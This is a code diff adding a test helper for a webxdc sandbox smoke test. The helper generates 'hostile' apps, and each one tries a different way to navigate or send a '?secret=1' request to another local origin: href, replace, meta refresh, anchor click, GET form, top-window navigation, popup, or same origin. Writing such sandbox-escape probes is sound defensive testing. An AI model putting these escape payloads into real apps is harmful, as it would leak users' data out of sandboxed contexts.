@@ -110,3 +110,48 @@ export function demoEntries(): Array<{ name: string; size: number }> {
     out.push({ name: 'icon.png', size: atob(DEMO_ICON).length });
     return out;
 }
+
+/**
+ * The ways out a hostile app tries (`hostileApp`), each in an instance of
+ * its own: navigating its own frame (`href`, `replace`, a refresh `meta`,
+ * an `anchor` without target, a GET `form`), the window around it (`top`),
+ * a popup (`open`), and the same to the page's own origin (`same`). Dev and
+ * the smoke only (tools/smoke-webkit.py "webxdc seal"), never a fixture.
+ */
+export const HOSTILE_WAYS = ['href', 'replace', 'meta', 'anchor', 'form', 'top', 'open', 'same'] as const;
+export type HostileWay = (typeof HOSTILE_WAYS)[number];
+
+/**
+ * An app that tries one way out: it says so first (an update whose info is
+ * "tried <way>"), then goes for `/leak-<way>` on another origin of the same
+ * server (localhost for 127.0.0.1 and back), or on the page's own for
+ * `same`. The smoke's server notes every /leak-* request it gets.
+ */
+export function hostileApp(way: HostileWay): { name: string; icon: string; files: Record<string, string> } {
+    const html = `<!doctype html><html><head><meta charset="utf-8"><title>Hostile</title><script src="webxdc.js"></script></head>
+<body><p id="w">hostile ${way}</p><script src="app.js"></script></body></html>`;
+    const js = `(function () {
+  var way = ${JSON.stringify(way)};
+  var other = location.hostname === 'localhost' ? '127.0.0.1' : 'localhost';
+  var target = way === 'same' ? '/leak-same?secret=1' : location.protocol + '//' + other + ':' + location.port + '/leak-' + way + '?secret=1';
+  webxdc.sendUpdate({ payload: { tried: way }, info: 'tried ' + way });
+  setTimeout(function () {
+    try {
+      if (way === 'href' || way === 'same') location.href = target;
+      else if (way === 'replace') location.replace(target);
+      else if (way === 'meta') { var m = document.createElement('meta'); m.httpEquiv = 'refresh'; m.content = '0;url=' + target; document.head.appendChild(m); }
+      else if (way === 'anchor') { var a = document.createElement('a'); a.href = target; document.body.appendChild(a); a.click(); }
+      else if (way === 'form') { var f = document.createElement('form'); f.method = 'GET'; f.action = target; document.body.appendChild(f); f.submit(); }
+      else if (way === 'top') top.location.href = target;
+      else if (way === 'open') window.open(target);
+    } catch (e) {}
+  }, 300);
+})();
+`;
+    const b64 = (text: string) => {
+        let s = '';
+        for (const b of new TextEncoder().encode(text)) s += String.fromCharCode(b);
+        return btoa(s);
+    };
+    return { name: `Hostile ${way}`, icon: DEMO_ICON, files: { 'index.html': b64(html), 'app.js': b64(js) } };
+}
